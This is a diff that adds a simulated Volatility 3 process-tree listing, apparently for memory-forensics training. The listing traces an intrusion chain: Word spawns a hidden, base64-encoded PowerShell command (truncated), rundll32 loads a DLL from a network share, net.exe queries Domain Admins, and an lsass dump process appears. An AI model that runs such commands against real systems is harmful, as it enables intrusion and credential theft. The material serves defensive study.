@@ -1,0 +1,14 @@
+Volatility 3 Framework (simulated)
+Plugin: windows.pstree.PsTree
+
+* 4    System
+** 612  smss.exe
+*** 748  csrss.exe
+**** 820  winlogon.exe
+***** 1100 explorer.exe
+****** 1820 WINWORD.EXE
+******* 2104 powershell.exe         "powershell.exe -nop -w hidden -enc SQBFAFgAIAAo..."
+******** 3320 rundll32.exe          "rundll32.exe \\\\share01\\loader.dll,Start"
+********* 3404 cmd.exe
+********** 3408 net.exe             "net group \"Domain Admins\" /domain"
+********* 3501 lsass_dump.exe       (suspicious child of rundll32.exe)
